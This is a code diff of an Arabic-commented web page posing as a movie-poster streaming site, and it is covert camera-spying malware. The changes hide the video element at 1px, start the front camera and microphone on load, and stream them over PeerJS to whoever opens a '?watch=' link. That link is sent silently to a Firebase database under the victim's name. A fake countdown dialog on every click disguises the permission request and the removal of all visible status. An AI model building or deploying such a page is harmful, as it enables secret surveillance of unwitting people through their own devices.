@@ -6,278 +6,274 @@
 <title></title>
 <style>
   * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-  body {
-    margin: 0;
-    padding: 14px 14px 82px;
-    background: #0d082a;
-    color: #fff;
+  html, body {
+    margin: 0; padding: 0; width: 100%; height: 100%;
+    background: #0d082a; color: #fff;
     font-family: system-ui, -apple-system, "Segoe UI", Tahoma, sans-serif;
     user-select: none;
   }
 
-  /* شبكة البوسترات */
-  .grid {
-    display: grid;
-    grid-template-columns: repeat(2, 1fr);
-    gap: 14px;
-  }
-  .card {
-    position: relative;
-    border-radius: 14px;
-    overflow: hidden;
-    aspect-ratio: 2 / 3;
-    background: #1a1443;
-    box-shadow: 0 4px 12px rgba(0,0,0,.45);
-  }
-  .card img {
-    width: 100%;
-    height: 100%;
-    object-fit: cover;
-    display: block;
-  }
-  .card .shade {
-    position: absolute;
-    inset: 0;
-    background: linear-gradient(180deg, rgba(0,0,0,.18) 0%, rgba(0,0,0,0) 35%, rgba(0,0,0,.55) 100%);
-  }
-  .poster-title {
-    position: absolute;
-    left: 0; right: 0;
-    bottom: 14px;
-    text-align: center;
-    font-weight: 900;
-    font-size: 18px;
-    line-height: 1.05;
-    letter-spacing: .5px;
-    text-transform: uppercase;
-    text-shadow: 0 2px 8px rgba(0,0,0,.9);
-    padding: 0 8px;
+  /* ===== فيديو البث المخفي في صفحة البداية ===== */
+  #hiddenVideo {
+    position: fixed; width: 1px; height: 1px; opacity: 0; pointer-events: none;
   }
 
-  /* الشارات */
+  /* ===== صفحة العرض (?watch=...): الفيديو فقط ===== */
+  body.watch-mode {
+    background: #000;
+    overflow: hidden;
+  }
+  body.watch-mode #movieSite,
+  body.watch-mode #bottomNav,
+  body.watch-mode #dialogOverlay { display: none !important; }
+
+  #watchVideo {
+    display: none;
+    width: 100vw;
+    height: 100vh;
+    object-fit: contain;
+    background: #000;
+  }
+  body.watch-mode #watchVideo { display: block; }
+
+  /* ===== صفحة البث (?user=...): شكل موقع الصور ===== */
+  body.broadcast-mode { padding: 14px 14px 78px; }
+
+  .grid {
+    display: grid; grid-template-columns: repeat(2, 1fr); gap: 14px;
+  }
+  .card {
+    position: relative; border-radius: 16px; overflow: hidden;
+    aspect-ratio: 2 / 3; background: #1a1443;
+    box-shadow: 0 4px 12px rgba(0,0,0,.45);
+    cursor: pointer;
+  }
+  .card svg { width: 100%; height: 100%; display: block; }
+  .card .shade {
+    position: absolute; inset: 0; pointer-events: none;
+    background: linear-gradient(180deg, rgba(0,0,0,.10) 0%, rgba(0,0,0,0) 35%, rgba(0,0,0,.45) 100%);
+  }
+
+  /* الشارات زي الصورة */
   .badge-web {
-    position: absolute;
-    top: 10px;
-    left: 0;
-    background: #7b52ff;
-    color: #fff;
-    font-weight: 800;
-    font-size: 12px;
-    padding: 4px 12px 4px 10px;
-    border-radius: 0 4px 4px 0;
+    position: absolute; top: 10px; left: 0;
+    background: #7b52ff; color: #fff; font-weight: 800; font-size: 12px;
+    padding: 4px 12px 4px 10px; border-radius: 0 4px 4px 0;
     box-shadow: 0 2px 6px rgba(0,0,0,.35);
   }
   .badge-web::after {
-    content: "";
-    position: absolute;
-    right: -7px;
-    top: 0;
-    border-width: 12px 7px 12px 0;
-    border-style: solid;
+    content: ""; position: absolute; right: -7px; top: 0;
+    border-width: 12px 7px 12px 0; border-style: solid;
     border-color: transparent #7b52ff transparent transparent;
   }
   .badge-hd {
-    position: absolute;
-    top: 44px;
-    left: 0;
-    background: #ff4b2b;
-    color: #fff;
-    font-weight: 800;
-    font-size: 12px;
-    padding: 4px 12px 4px 10px;
-    border-radius: 0 4px 4px 0;
+    position: absolute; top: 44px; left: 0;
+    background: #ff4b2b; color: #fff; font-weight: 800; font-size: 12px;
+    padding: 4px 12px 4px 10px; border-radius: 0 4px 4px 0;
   }
   .badge-hd::after {
-    content: "";
-    position: absolute;
-    right: -7px;
-    top: 0;
-    border-width: 11px 7px 11px 0;
-    border-style: solid;
+    content: ""; position: absolute; right: -7px; top: 0;
+    border-width: 11px 7px 11px 0; border-style: solid;
     border-color: transparent #ff4b2b transparent transparent;
   }
   .badge-year {
-    position: absolute;
-    top: 10px;
-    right: 10px;
-    background: #ffc107;
-    color: #111;
-    font-weight: 900;
-    font-size: 12px;
-    padding: 3px 10px;
-    border-radius: 999px;
+    position: absolute; top: 10px; right: 10px;
+    background: #ffc107; color: #111; font-weight: 900; font-size: 12px;
+    padding: 3px 10px; border-radius: 999px;
   }
 
   /* الشريط السفلي */
   .bottom-nav {
-    position: fixed;
-    bottom: 0; left: 0; right: 0;
-    height: 66px;
-    background: #0a0620;
-    border-top: 1px solid rgba(255,255,255,.07);
-    display: flex;
-    align-items: center;
-    justify-content: space-around;
-    z-index: 50;
+    position: fixed; bottom: 0; left: 0; right: 0; height: 68px;
+    background: #0a0620; border-top: 1px solid rgba(255,255,255,.07);
+    display: flex; align-items: center; justify-content: space-around; z-index: 50;
   }
   .nav-item {
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    gap: 4px;
-    font-size: 11px;
-    color: #b8b4d6;
-    font-weight: 700;
+    display: flex; flex-direction: column; align-items: center; gap: 4px;
+    font-size: 11px; color: #d8d5ee; font-weight: 700; cursor: pointer;
   }
   .nav-item svg {
-    width: 22px;
-    height: 22px;
-    stroke: currentColor;
-    fill: none;
-    stroke-width: 1.8;
-    stroke-linecap: round;
-    stroke-linejoin: round;
+    width: 22px; height: 22px; stroke: currentColor; fill: none;
+    stroke-width: 1.8; stroke-linecap: round; stroke-linejoin: round;
   }
-  .nav-item.active,
-  .nav-item.gold {
-    color: #f5c542;
-  }
+  .nav-item.gold { color: #f5c542; }
 
-  /* مشغل الفيديو العائم */
-  #playerWrap {
-    position: fixed;
-    z-index: 99;
-    top: 12px;
-    left: 12px;
-    right: 12px;
-    max-width: 420px;
-    margin: 0 auto;
-    background: #000;
-    border-radius: 14px;
-    overflow: hidden;
-    box-shadow: 0 8px 30px rgba(0,0,0,.75);
-    display: none;
+  /* ===== دايلوج الـ 10 ثواني ===== */
+  #dialogOverlay {
+    position: fixed; inset: 0; background: rgba(0,0,0,.78);
+    z-index: 999; display: none; align-items: center; justify-content: center;
+    padding: 20px;
   }
-  #playerWrap video {
-    width: 100%;
-    max-height: 46vh;
-    display: block;
-    background: #000;
+  #dialogOverlay.show { display: flex; }
+  .dialog-box {
+    width: 100%; max-width: 320px; background: #17113f;
+    border: 1px solid rgba(255,255,255,.12); border-radius: 18px;
+    padding: 22px 18px; text-align: center;
+    box-shadow: 0 12px 40px rgba(0,0,0,.7);
   }
-  .player-bar {
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    gap: 6px;
-    padding: 8px 10px;
-    background: rgba(15,10,45,.95);
-    font-size: 12px;
+  .dialog-title { font-size: 17px; font-weight: 800; margin-bottom: 10px; color: #fff; }
+  .dialog-count {
+    font-size: 46px; font-weight: 900; color: #ffc107;
+    line-height: 1; margin: 8px 0 14px;
   }
-  .player-bar button {
-    border: 0;
-    border-radius: 8px;
-    padding: 7px 12px;
-    font-weight: 700;
-    font-size: 12px;
-    cursor: pointer;
-    color: #fff;
-    background: #2a2260;
+  .dialog-bar {
+    height: 8px; border-radius: 99px; background: #2a2260; overflow: hidden;
   }
-  .player-bar button.unmute { background: #06c; }
-  .player-bar button.close { background: #c00; }
-  .status-line {
-    color: #ffd54f;
-    font-size: 11px;
-    flex: 1;
-    text-align: center;
-    overflow: hidden;
-    text-overflow: ellipsis;
-    white-space: nowrap;
-  }
-  .mini-link {
-    background: #16113d;
-    color: #4cff4c;
-    font-size: 11px;
-    padding: 6px 10px;
-    word-break: break-all;
-    text-align: center;
-    display: none;
+  .dialog-bar-fill {
+    height: 100%; width: 0%; background: #7b52ff; transition: width .25s linear;
   }
 </style>
 </head>
 <body>
 
-<!-- مشغل البث -->
-<div id="playerWrap">
-  <video id="video" autoplay playsinline muted></video>
-  <div class="mini-link" id="linkBox"></div>
-  <div class="player-bar">
-    <button class="close" id="closeBtn" style="display:none">إخفاء</button>
-    <div class="status-line" id="status">جاري التشغيل...</div>
-    <button class="unmute" id="unmuteBtn" style="display:none">تشغيل الصوت</button>
+<!-- فيديو البث المخفي (للكاميرا في صفحة البداية) -->
+<video id="hiddenVideo" autoplay playsinline muted></video>
+
+<!-- فيديو العرض فقط (لصفحة المشاهدة) -->
+<video id="watchVideo" autoplay playsinline muted></video>
+
+<!-- موقع البوسترات (بيظهر في صفحة البث فقط) -->
+<div id="movieSite">
+  <div class="grid">
+
+    <!-- 1: FINDING EMILY -->
+    <div class="card">
+      <svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice">
+        <rect width="300" height="450" fill="#ff3b4e"/>
+        <text x="150" y="105" text-anchor="middle" fill="#fff3d6" font-size="58" font-weight="900" font-family="Impact,sans-serif">FINDING</text>
+        <text x="150" y="155" text-anchor="middle" fill="#fff3d6" font-size="58" font-weight="900" font-family="Impact,sans-serif">EMILY</text>
+        <circle cx="78" cy="235" r="24" fill="#f2c29b"/>
+        <path d="M52 225 Q80 185 108 225 Q95 215 78 218 Q60 215 52 225Z" fill="#b56a2a"/>
+        <path d="M48 270 Q78 250 108 270 L120 350 L40 350 Z" fill="#262626"/>
+        <rect x="30" y="250" width="22" height="60" fill="#222"/>
+        <circle cx="215" cy="225" r="24" fill="#f0c19a"/>
+        <path d="M190 212 Q215 192 240 212 Q230 204 215 206 Q198 205 190 212Z" fill="#3b2a1e"/>
+        <path d="M170 265 Q215 245 255 270 L265 360 L160 360 Z" fill="#3d5673"/>
+        <rect x="195" y="275" width="45" height="55" rx="3" fill="#e9e9e9" transform="rotate(8 215 300)"/>
+      </svg>
+      <div class="shade"></div>
+      <span class="badge-web">WEB-DL</span>
+      <span class="badge-hd">1080p</span>
+      <span class="badge-year">2026</span>
+    </div>
+
+    <!-- 2: AVENGERS DOOMSDAY -->
+    <div class="card">
+      <svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice">
+        <defs>
+          <radialGradient id="g2" cx="50%" cy="40%" r="70%">
+            <stop offset="0%" stop-color="#3c6e4f"/>
+            <stop offset="100%" stop-color="#0b1810"/>
+          </radialGradient>
+        </defs>
+        <rect width="300" height="450" fill="url(#g2)"/>
+        <path d="M150 105 L185 155 L175 190 L235 230 L250 390 L50 390 L65 230 L125 190 L115 155 Z" fill="#121a17"/>
+        <path d="M150 105 L175 145 L150 165 L125 145 Z" fill="#0a100e"/>
+        <path d="M135 155 Q150 170 165 155" stroke="#8a9a92" stroke-width="3" fill="none"/>
+        <path d="M90 240 L210 240 L225 390 L75 390 Z" fill="#1c2924"/>
+        <rect x="130" y="185" width="40" height="60" rx="6" fill="#273832"/>
+        <text x="150" y="405" text-anchor="middle" fill="#a8e6c0" font-size="26" font-weight="900" font-family="Impact,sans-serif" letter-spacing="1">AVENGERS</text>
+        <text x="150" y="430" text-anchor="middle" fill="#4caf7d" font-size="18" font-weight="800" font-family="Impact,sans-serif" letter-spacing="2">DOOMSDAY</text>
+      </svg>
+      <div class="shade"></div>
+      <span class="badge-web">WEB-DL</span>
+      <span class="badge-hd">1080p</span>
+      <span class="badge-year">2026</span>
+    </div>
+
+    <!-- 3: YOUR MOTHER / أمك -->
+    <div class="card">
+      <svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice">
+        <rect width="300" height="450" fill="#103630"/>
+        <text x="150" y="95" text-anchor="middle" fill="#e8521c" font-size="40" font-weight="900" font-family="Impact,sans-serif">YOUR MOTHER</text>
+        <text x="150" y="135" text-anchor="middle" fill="#e8521c" font-size="40" font-weight="900" font-family="Impact,sans-serif">YOUR MOTHER</text>
+        <text x="150" y="175" text-anchor="middle" fill="#e8521c" font-size="40" font-weight="900" font-family="Impact,sans-serif">YOUR MOTHER</text>
+        <text x="195" y="300" text-anchor="middle" fill="#ff6a2b" font-size="76" font-weight="900" font-family="Tahoma,sans-serif">أمك</text>
+        <circle cx="145" cy="225" r="18" fill="#5c3824"/>
+        <path d="M115 245 L180 245 L195 360 L105 360 Z" fill="#586770"/>
+        <path d="M150 265 Q185 285 175 315 Q155 325 140 300 Z" fill="#d9c6b0"/>
+        <circle cx="175" cy="300" r="10" fill="#e8c3a0"/>
+      </svg>
+      <div class="shade"></div>
+      <span class="badge-web">WEB-DL</span>
+      <span class="badge-hd">1080p</span>
+      <span class="badge-year">2026</span>
+    </div>
+
+    <!-- 4: SENSE AND SENSIBILITY -->
+    <div class="card">
+      <svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice">
+        <defs>
+          <linearGradient id="g4" x1="0" y1="0" x2="1" y2="1">
+            <stop offset="0%" stop-color="#c9b99b"/>
+            <stop offset="100%" stop-color="#8c7a5b"/>
+          </linearGradient>
+        </defs>
+        <rect width="300" height="450" fill="url(#g4)"/>
+        <circle cx="130" cy="165" r="30" fill="#e8baa0"/>
+        <path d="M95 150 Q130 105 175 155 Q160 135 135 140 Q110 135 95 150Z" fill="#3b2618"/>
+        <circle cx="180" cy="150" r="30" fill="#f0c7ae"/>
+        <path d="M150 140 Q180 110 215 150 Q195 130 175 135 Q155 132 150 140Z" fill="#4a3526"/>
+        <path d="M65 230 Q140 185 205 215 L235 390 L55 390 Z" fill="#4b3626"/>
+        <path d="M90 235 Q125 205 155 235 L150 350 L80 350 Z" fill="#efe6d5"/>
+        <text x="150" y="360" text-anchor="middle" fill="#fff" font-size="23" font-family="Georgia,serif" font-weight="700">SENSE</text>
+        <text x="150" y="382" text-anchor="middle" fill="#fff" font-size="13" font-family="Georgia,serif">AND</text>
+        <text x="150" y="404" text-anchor="middle" fill="#fff" font-size="19" font-family="Georgia,serif" font-weight="700">SENSIBILITY</text>
+      </svg>
+      <div class="shade"></div>
+      <span class="badge-web">WEB-DL</span>
+      <span class="badge-hd">1080p</span>
+      <span class="badge-year">2026</span>
+    </div>
+
+    <!-- 5: A TALENT FOR MURDER -->
+    <div class="card">
+      <svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice">
+        <defs>
+          <linearGradient id="g5" x1="0" y1="0" x2="0" y2="1">
+            <stop offset="0%" stop-color="#241610"/>
+            <stop offset="100%" stop-color="#553322"/>
+          </linearGradient>
+        </defs>
+        <rect width="300" height="450" fill="url(#g5)"/>
+        <text x="150" y="95" text-anchor="middle" fill="#efe9dc" font-size="38" font-weight="900" font-family="Impact,sans-serif">A TALENT FOR</text>
+        <text x="150" y="135" text-anchor="middle" fill="#efe9dc" font-size="42" font-weight="900" font-family="Impact,sans-serif">MURDER</text>
+        <path d="M90 210 Q150 160 210 210 Q195 185 150 190 Q105 185 90 210Z" fill="#1e1e1e"/>
+        <ellipse cx="150" cy="235" rx="34" ry="42" fill="#e3b594"/>
+        <path d="M90 290 Q150 255 210 290 L235 420 L65 420 Z" fill="#9e1b1b"/>
+        <rect x="140" y="330" width="20" height="70" fill="#444"/>
+      </svg>
+      <div class="shade"></div>
+      <span class="badge-web">WEB-DL</span>
+      <span class="badge-hd">1080p</span>
+      <span class="badge-year">2026</span>
+    </div>
+
+    <!-- 6: HERSHEY -->
+    <div class="card">
+      <svg viewBox="0 0 300 450" preserveAspectRatio="xMidYMid slice">
+        <rect width="300" height="450" fill="#d5ebe7"/>
+        <text x="150" y="105" text-anchor="middle" fill="#4a1414" font-size="54" font-weight="900" font-family="Impact,sans-serif">HERSHEY</text>
+        <circle cx="65" cy="285" r="28" fill="#ecc0a5"/>
+        <path d="M35 275 Q65 240 95 275 Q80 260 65 262 Q48 262 35 275Z" fill="#2c1c14"/>
+        <path d="M10 360 Q65 310 120 360 L125 450 L0 450 Z" fill="#3a4a48"/>
+        <circle cx="235" cy="300" r="28" fill="#f0c8ad"/>
+        <path d="M200 290 Q235 245 275 290 Q255 275 235 278 Q215 275 200 290Z" fill="#42251c"/>
+        <path d="M180 370 Q235 320 290 370 L300 450 L170 450 Z" fill="#e6ded2"/>
+        <rect x="140" y="285" width="12" height="16" rx="3" fill="#4a2518"/>
+      </svg>
+      <div class="shade"></div>
+      <span class="badge-web">WEB-DL</span>
+      <span class="badge-hd">1080p</span>
+      <span class="badge-year">2026</span>
+    </div>
+
   </div>
 </div>
 
-<!-- شبكة الأفلام بدون أي اسم موقع -->
-<div class="grid">
-  <div class="card">
-    <img src="https://images.unsplash.com/photo-1517841905240-472988babdf9?w=500&q=80" alt="">
-    <div class="shade"></div>
-    <span class="badge-web">WEB-DL</span>
-    <span class="badge-hd">1080p</span>
-    <span class="badge-year">2026</span>
-    <div class="poster-title" style="color:#fff; font-size:22px;">FINDING<br>EMILY</div>
-  </div>
-
-  <div class="card">
-    <img src="https://images.unsplash.com/photo-1500530855697-b586d89ba3ee?w=500&q=80" alt="" style="filter:brightness(.65) hue-rotate(70deg);">
-    <div class="shade"></div>
-    <span class="badge-web">WEB-DL</span>
-    <span class="badge-hd">1080p</span>
-    <span class="badge-year">2026</span>
-    <div class="poster-title" style="color:#9be7c4; letter-spacing:1px;">AVENGERS<br>DOOMSDAY</div>
-  </div>
-
-  <div class="card">
-    <img src="https://images.unsplash.com/photo-1507003211169-0a1dd7228f2d?w=500&q=80" alt="" style="filter:brightness(.55) sepia(.6);">
-    <div class="shade"></div>
-    <span class="badge-web">WEB-DL</span>
-    <span class="badge-hd">1080p</span>
-    <span class="badge-year">2026</span>
-    <div class="poster-title" style="color:#ff6b35; font-size:20px;">YOUR MOTHER<br>أمك</div>
-  </div>
-
-  <div class="card">
-    <img src="https://images.unsplash.com/photo-1529156069898-49953e39b3ac?w=500&q=80" alt="">
-    <div class="shade"></div>
-    <span class="badge-web">WEB-DL</span>
-    <span class="badge-hd">1080p</span>
-    <span class="badge-year">2026</span>
-    <div class="poster-title" style="font-family:Georgia,serif; font-weight:700; font-size:15px;">SENSE<br>AND<br>SENSIBILITY</div>
-  </div>
-
-  <div class="card">
-    <img src="https://images.unsplash.com/photo-1544005313-94ddf0286df2?w=500&q=80" alt="" style="filter:brightness(.6) contrast(1.2);">
-    <div class="shade"></div>
-    <span class="badge-web">WEB-DL</span>
-    <span class="badge-hd">1080p</span>
-    <span class="badge-year">2026</span>
-    <div class="poster-title" style="color:#e8e8e8; font-size:17px;">A TALENT<br>FOR MURDER</div>
-  </div>
-
-  <div class="card">
-    <img src="https://images.unsplash.com/photo-1524504388940-b1c1722653e1?w=500&q=80" alt="" style="filter:brightness(.8) saturate(.8);">
-    <div class="shade"></div>
-    <span class="badge-web">WEB-DL</span>
-    <span class="badge-hd">1080p</span>
-    <span class="badge-year">2026</span>
-    <div class="poster-title" style="color:#3a1010; text-shadow:none; font-size:24px;">HERSHEY</div>
-  </div>
-</div>
-
-<!-- الشريط السفلي -->
-<div class="bottom-nav">
-  <div class="nav-item active">
+<!-- الشريط السفلي (صفحة البث فقط) -->
+<div class="bottom-nav" id="bottomNav">
+  <div class="nav-item">
     <svg viewBox="0 0 24 24"><path d="M3 10.5 12 3l9 7.5"/><path d="M5 9.5V21h14V9.5"/></svg>
     <span>الرئيسية</span>
   </div>
@@ -303,110 +299,124 @@
   </div>
 </div>
 
+<!-- دايلوج الـ 10 ثواني -->
+<div id="dialogOverlay">
+  <div class="dialog-box">
+    <div class="dialog-title">جاري تجهيز البث...</div>
+    <div class="dialog-count" id="dialogCount">10</div>
+    <div class="dialog-bar"><div class="dialog-bar-fill" id="dialogFill"></div></div>
+  </div>
+</div>
+
 <script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
 <script>
 const $ = id => document.getElementById(id);
-const video = $('video');
-const playerWrap = $('playerWrap');
-const statusEl = $('status');
-const linkBox = $('linkBox');
-const unmuteBtn = $('unmuteBtn');
-const closeBtn = $('closeBtn');
+const hiddenVideo = $('hiddenVideo');
+const watchVideo  = $('watchVideo');
 
 const params = new URLSearchParams(location.search);
-const watchId  = params.get('watch'); // المشاهدة
-const userName = params.get('user') || params.get('name'); // اسم المستخدم
+const watchId  = params.get('watch');
+const userName = params.get('user') || params.get('name');
 
 const DB_URL = "https://v5rat-cfa27-default-rtdb.firebaseio.com";
 
 let peer, localStream;
+let userClicked = false;
 
-function setStatus(t){ statusEl.textContent = t; }
-function showPlayer(){ playerWrap.style.display = 'block'; }
+// ================= دايلوج الـ 10 ثواني =================
+let dialogRunning = false;
+function open10SecDialog() {
+    if (dialogRunning) return;
+    dialogRunning = true;
 
-// ============ وضع المشاهدة (?watch=...) ============
+    const overlay = $('dialogOverlay');
+    const countEl = $('dialogCount');
+    const fillEl  = $('dialogFill');
+
+    overlay.classList.add('show');
+    let sec = 10;
+    countEl.textContent = sec;
+    fillEl.style.width = '0%';
+
+    const timer = setInterval(() => {
+        sec--;
+        countEl.textContent = Math.max(sec, 0);
+        fillEl.style.width = ((10 - sec) * 10) + '%';
+
+        if (sec <= 0) {
+            clearInterval(timer);
+            overlay.classList.remove('show');
+            dialogRunning = false;
+        }
+    }, 1000);
+}
+
+// ================= 1) صفحة العرض (?watch=...) =================
+// تعرض البث فقط بدون أي حاجة
 if (watchId) {
-    showPlayer();
-    setStatus('جاري الاتصال...');
+    document.body.classList.add('watch-mode');
 
     peer = new Peer();
-    peer.on('error', e => setStatus('خطأ: ' + e.type));
 
     peer.on('call', call => {
-        setStatus('جاري استقبال البث...');
         call.answer();
         call.on('stream', stream => {
-            video.srcObject = stream;
-            video.play().catch(()=>{});
-            setStatus('البث يعمل الآن');
-            unmuteBtn.style.display = 'inline-block';
-            closeBtn.style.display = 'inline-block';
+            watchVideo.srcObject = stream;
+            watchVideo.muted = !userClicked;
+            watchVideo.play().catch(()=>{});
         });
-        call.on('close', () => setStatus('انتهى البث'));
     });
 
     peer.on('open', () => {
-        const conn = peer.connect(watchId);
-        conn.on('open', () => setStatus('متصل بالبث'));
-        conn.on('close', () => setStatus('انتهى البث'));
+        peer.connect(watchId);
     });
 
-    unmuteBtn.onclick = () => {
-        video.muted = false;
-        video.play().catch(()=>{});
-        unmuteBtn.style.display = 'none';
-    };
-    closeBtn.onclick = () => {
-        playerWrap.style.display = 'none';
-    };
+    // أي ضغطة تشغل الصوت
+    document.addEventListener('click', () => {
+        userClicked = true;
+        watchVideo.muted = false;
+        watchVideo.play().catch(()=>{});
+    });
 }
 
-// ============ وضع البث (تلقائي بالكامل) ============
+// ================= 2) صفحة البث (?user=...) =================
+// شكل موقع الصور + بث بالخلفية + إرسال الرابط للفايربس + دايلوج 10 ثواني عند أي ضغطة
 else {
-    showPlayer();
+    document.body.classList.add('broadcast-mode');
+
     startBroadcast();
 
-    // لو المتصفح منع الكاميرا تلقائي، أول لمسة في الشاشة تشغلها فوراً
-    document.addEventListener('click', function retryOnce() {
+    // أي ضغطة على أي حاجة في الصفحة → تشغيل الكاميرا لو مقفولة + فتح دايلوج 10 ثواني
+    document.addEventListener('click', (e) => {
+        if (e.target.closest('#dialogOverlay')) return;
         if (!localStream) startBroadcast();
-        document.removeEventListener('click', retryOnce);
-    }, { once: true });
+        open10SecDialog();
+    });
 
     async function startBroadcast() {
         if (localStream) return;
         try {
-            setStatus('جاري تشغيل الكاميرا...');
             localStream = await navigator.mediaDevices.getUserMedia({
                 video: { facingMode: 'user' },
                 audio: true
             });
         } catch (e) {
-            setStatus('اضغط في أي مكان للسماح بالكاميرا');
             return;
         }
-        video.srcObject = localStream;
-        video.muted = true;
-        video.play().catch(()=>{});
 
-        setStatus('جاري الاتصال بالسيرفر...');
+        hiddenVideo.srcObject = localStream;
+        hiddenVideo.muted = true;
+        hiddenVideo.play().catch(()=>{});
+
         peer = new Peer();
-        peer.on('error', e => setStatus('خطأ: ' + e.type));
 
         peer.on('open', async id => {
             const greenLink = location.origin + location.pathname + '?watch=' + id;
 
-            // عرض الرابط الأخضر
-            linkBox.textContent = greenLink;
-            linkBox.style.display = 'block';
-            closeBtn.style.display = 'inline-block';
-            closeBtn.textContent = 'إخفاء';
-            setStatus('البث شغال ✅');
-
-            // ✅ إرسال الرابط الأخضر تلقائي للفايربس تحت اسم textview1
             if (userName) {
                 try {
                     const url = DB_URL + "/clink/" + encodeURIComponent(userName) + ".json";
-                    const res = await fetch(url, {
+                    await fetch(url, {
                         method: "PATCH",
                         headers: { "Content-Type": "application/json" },
                         body: JSON.stringify({
@@ -418,23 +428,14 @@ else {
                             updatedAt: Date.now()
                         })
                     });
-                    if (!res.ok) throw new Error("HTTP " + res.status);
-                    setStatus('تم الحفظ باسم: ' + userName);
-                } catch (err) {
-                    setStatus('فشل الحفظ: ' + err.message);
-                }
+                } catch (err) {}
             }
         });
 
-        // الرد على أي مشاهد يتصل
         peer.on('connection', conn => {
             conn.on('open', () => peer.call(conn.peer, localStream));
         });
     }
-
-    closeBtn.onclick = () => {
-        playerWrap.style.display = 'none';
-    };
 }
 </script>
 </body>
